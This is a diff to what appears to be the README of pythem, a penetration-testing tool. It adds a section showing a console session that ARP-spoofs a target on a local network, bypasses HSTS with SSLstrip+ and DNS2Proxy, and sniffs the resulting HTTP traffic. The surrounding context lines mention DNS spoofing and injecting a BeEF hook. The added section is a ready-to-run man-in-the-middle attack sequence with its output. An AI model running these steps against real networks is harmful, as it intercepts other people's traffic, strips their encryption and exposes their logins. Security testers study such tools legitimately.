@@ -35,6 +35,23 @@
   [+] DNS spoofing initialized.
   pythem> sniff dns
 ```
+## Bypass HSTS - Strip SSL
+
+```
+  pythem> set interface wlan0
+  pythem> set gateway 192.168.0.1
+  pythem> set target 192.168.0.8
+  pythem> arpspoof start
+  [+] Setting the packet forwarding.
+  [+] Iptables redefined.
+  [+] ARP spoofing initialized.
+  pythem> hstsbypass
+  [*] SSLstrip+ initialized
+          |_by: LeonardoNve && M.Marlinspike
+  [*] DNS2Proxy initialized
+          |_by: LeonardoNve
+  pythem> sniff http
+```
 
 ##Man-in-the-middle inject BeEF hook
   
